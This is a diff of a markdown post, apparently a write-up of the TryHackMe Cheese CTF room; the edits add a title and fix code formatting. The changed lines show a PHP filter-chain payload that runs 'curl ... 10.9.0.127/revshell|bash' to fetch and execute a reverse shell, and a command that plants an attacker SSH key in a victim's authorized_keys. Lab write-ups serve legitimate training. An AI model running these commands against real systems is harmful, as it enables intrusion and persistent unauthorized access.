@@ -7,6 +7,7 @@ logo: "/assets/images/cheese_ctf.png"
 tags: [TryHackMe, SQLi]
 order: 3
 author: nazy
+title: TryHackMe Cheese CTF
 permalink: /en/Tryhackme_CheeseCTF
 translation_url: /Tryhackme_CheeseCTF
 platform: TryHackMe
@@ -77,7 +78,7 @@ On our machine, we'll try to achieve remote code execution using a method called
 I set up the [https://github.com/synacktiv/php\_filter\_chain\_generator.git](https://github.com/synacktiv/php_filter_chain_generator.git) repo on my Kali machine.
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> git clone [https://github.com/synacktiv/php\_filter\_chain\_generator.git](https://github.com/synacktiv/php_filter_chain_generator.git)
+<span class="highlight">nzy@kali$</span> git clone https://github.com/synacktiv/php_filter_chain_generator.git
 </div>
 
 
@@ -100,7 +101,7 @@ We'll achieve remote code execution by having the victim system connect to this 
 After creating the shell and making it accessible, let's create a filter chain using the tool we downloaded, targeting the victim system's URL.
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> python3 php\_filter\_chain\_generator.py --chain '?= \`curl -s -L 10.9.0.127/revshell|bash\` ?'
+<span class="highlight">nzy@kali$</span> python3 php_filter_chain_generator.py --chain '&lt;?= `curl -s -L 10.9.0.127/revshell|bash` ?&gt;'
 </div>
 
 Let's copy the long lines from its output. We'll use this output in Step 5.
@@ -156,7 +157,7 @@ Let's go back to the shell terminal and add the ssh key to the file.
 
 <div class="code-window">
 <br>
-<span class="highlight">nzy@kali$</span> echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINoaiZgti9CA7VtKc8G6LUaUIP9QJL/mO4GT/KSWI1Sg root@kali" > /home/comte/.ssh/authorized\_keys
+<span class="highlight">nzy@kali$</span> echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAINoaiZgti9CA7VtKc8G6LUaUIP9QJL/mO4GT/KSWI1Sg root@kali" > /home/comte/.ssh/authorized_keys
 </div>
 
 After adding it, we can log in on our own Kali machine with the ssh comte@ip\_adress command.
